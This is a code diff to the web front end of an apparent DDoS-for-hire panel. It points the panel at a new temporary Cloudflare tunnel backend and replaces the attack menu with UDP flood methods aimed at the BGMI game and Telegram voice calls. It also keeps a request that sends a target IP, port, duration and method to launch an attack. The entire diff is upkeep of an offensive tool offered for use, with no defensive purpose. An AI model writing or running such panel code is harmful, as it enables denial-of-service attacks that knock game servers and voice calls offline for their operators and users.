@@ -167,8 +167,8 @@
         let statsInterval = null;
         let currentUser = '';
 
-        // === THE LIVE WORKING BACKEND URL ===
-        const API_URL = 'https://engineering-coupons-ratios-burlington.trycloudflare.com';
+        // === UPDATED BACKEND URL ===
+        const API_URL = 'https://represented-advertising-indexes-mounts.trycloudflare.com';
 
         function esc(s) {
             return String(s ?? '').replace(/[&<>"']/g, c => ({
@@ -571,10 +571,13 @@
                             <div>
                                 <label class="text-zinc-500 text-[10px]">Method Type</label>
                                 <select id="dash-method" class="artic-input w-full px-4 py-3 mt-1">
-                                    <option>BGMI-BLAST</option>
-                                    <option>UDP-BIG</option>
-                                    <option>TCP-SYN</option>
-                                    <option>RAKNET</option>
+                                    <option value="UDP-BGMI">BGMI (All Three)</option>
+                                    <option value="UDP-MAD">MAD</option>
+                                    <option value="UDP-THOR">THOR</option>
+                                    <option value="UDP-FLOOD">FLOOD</option>
+                                    <option value="TELEGRAM VC FLOOD">TELEGRAM VC FLOOD</option>
+                                    <option value="TELEGRAM VC MAD">TELEGRAM VC MAD</option>
+                                    <option value="TELEGRAM VC THOR">TELEGRAM VC THOR</option>
                                 </select>
                             </div>
                             <div>
@@ -735,7 +738,7 @@
                         'Content-Type': 'application/json',
                         'Authorization': `Bearer ${token}`
                     },
-                    body: JSON.stringify({ target: ip, port, method, duration: time })
+                    body: JSON.stringify({ target: ip, port, duration: time, method })
                 });
                 const data = await r.json().catch(() => ({}));
                 res.innerText = r.ok ? `✔ ${data.message}` : `❌ Error: ${data.error || 'failed'}`;
